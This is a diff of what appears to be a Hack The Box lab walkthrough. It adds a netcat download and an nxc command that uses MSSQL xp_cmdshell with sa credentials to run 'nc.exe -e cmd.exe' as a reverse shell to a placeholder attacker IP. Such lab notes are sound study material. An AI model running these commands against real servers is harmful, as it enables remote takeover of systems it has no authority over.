@@ -161,9 +161,10 @@ impacket-mssqlclient sequel.htb/'sa:MSSQLP@ssw0rd!'@10.129.232.128
 > RECONFIGURE
 > xp_cmdshell more "C:\SQL2019\ExpressAdv_ENU\sql-Configuration.INI"
 # Get reverse shell (https://www.hackingarticles.in/mssql-for-pentester-command-execution-with-xp_cmdshell/)
-apt install windows-binaries
+apt install windows-binaries # or wget https://github.com/int0x33/nc.exe/raw/refs/heads/master/nc64.exe
 nxc mssql 10.129.232.128 -u 'sa' -p 'MSSQLP@ssw0rd!' --local-auth --put-file /usr/share/windows-resources/binaries/nc.exe c:\\Users\\Public\\nc.exe
 nxc mssql 10.129.232.128 -u 'sa' -p 'MSSQLP@ssw0rd!' --put-file /usr/share/windows-resources/binaries/nc.exe c:\\Users\\Public\\nc.exe
+nxc mssql 10.129.232.128 -u 'sa' -p 'MSSQLP@ssw0rd!' -x "c:\\Users\\Public\\nc.exe -e cmd.exe <attacker_ip> <port>
 ```
 
 ## AD CS
